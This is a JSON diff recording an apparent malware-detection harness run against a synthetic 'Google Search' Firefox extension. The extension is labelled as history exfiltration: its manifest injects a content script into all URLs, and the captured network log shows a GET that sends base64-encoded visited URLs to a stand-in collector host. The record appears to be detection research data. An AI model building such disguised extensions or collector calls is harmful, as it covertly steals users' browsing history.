@@ -1,0 +1,174 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "google-search-contextmenu",
+    "name": "Google Search",
+    "version": "0.2.0.4"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-26T12:52:33Z",
+    "duration_s": 16.3,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 54622,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "s3nd-0x4f2a9c.test",
+        "method": "GET",
+        "path": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "description": "Do you use Bing or DuckDuckGo as default, but sometimes still have to resort back to google? This extension will add 'Search with google' to context menu so as to search selected text easily with google when required",
+    "manifest_version": 2,
+    "name": "Google Search",
+    "version": "0.2.0.4",
+    "permissions": [
+      "activeTab",
+      "contextMenus",
+      "tabs",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "icons": {
+      "48": "icons/48.png",
+      "96": "icons/96.png"
+    },
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": false,
+      "evasion": false,
+      "collector": "http://s3nd-0x4f2a9c.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.258,
+      "url": "http://s3nd-0x4f2a9c.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxjyl1q-6xo0sc",
+      "report_seq": 5,
+      "t_wall": 1795697557216
+    }
+  ],
+  "dom": [],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.005,
+      "api": "chrome.contextMenus.create",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "id",
+            "contexts",
+            "title",
+            "onclick"
+          ],
+          "id": "bing_search"
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxjyl1q-6xo0sc",
+      "report_seq": 2,
+      "t_wall": 1795697554963
+    },
+    {
+      "ts": 0.005,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxjyl1q-6xo0sc",
+      "report_seq": 3,
+      "t_wall": 1795697554963
+    },
+    {
+      "ts": 1.209,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwxjylus-53xf1l",
+      "report_seq": 2,
+      "t_wall": 1795697557214
+    },
+    {
+      "ts": 2.257,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwxjyl1q-6xo0sc",
+      "report_seq": 4,
+      "t_wall": 1795697557215
+    }
+  ]
+}
